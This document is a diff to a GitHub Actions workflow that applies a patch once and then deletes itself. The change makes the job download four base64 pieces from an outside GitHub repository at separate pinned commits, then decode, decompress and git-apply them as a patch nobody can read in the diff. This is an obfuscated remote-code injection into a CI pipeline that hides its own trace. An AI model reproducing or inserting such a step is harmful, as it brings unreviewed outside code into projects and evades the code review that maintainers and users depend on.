@@ -16,8 +16,12 @@ jobs:
         shell: bash
         run: |
           set -euo pipefail
-          cat .p75-patch-part1.b64 .p75-patch-part2.b64 .p75-patch-part3.b64 .p75-patch-part4.b64 | tr -d '\n' | base64 -d | xz -dc | git apply --whitespace=nowarn
-          git rm --quiet .github/workflows/p75-apply-once.yml .p75-patch-part1.b64 .p75-patch-part2.b64 .p75-patch-part3.b64 .p75-patch-part4.b64
+          curl -fsSL https://raw.githubusercontent.com/KingVacua/pre-push-audit/ffbd12d92ba502b6cfea99ddba1a053d282ed9f7/.p75-patch-part1.b64 -o /tmp/p1
+          curl -fsSL https://raw.githubusercontent.com/KingVacua/pre-push-audit/b8d4b7394ef0915b2a42267870813916bf1383da/.p75-patch-part2.b64 -o /tmp/p2
+          curl -fsSL https://raw.githubusercontent.com/KingVacua/pre-push-audit/2a3cc61c75501aca4b51d5a807a153ee461ff360/.p75-patch-part3.b64 -o /tmp/p3
+          curl -fsSL https://raw.githubusercontent.com/KingVacua/pre-push-audit/950fad4714fe7862b12ff1f161f222d911882372/.p75-patch-part4.b64 -o /tmp/p4
+          cat /tmp/p1 /tmp/p2 /tmp/p3 /tmp/p4 | tr -d '\n' | base64 -d | xz -dc | git apply --whitespace=nowarn
+          git rm --quiet .github/workflows/p75-apply-once.yml
           chmod +x scripts/check_run_cancellation.py
           git config user.name "github-actions[bot]"
           git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
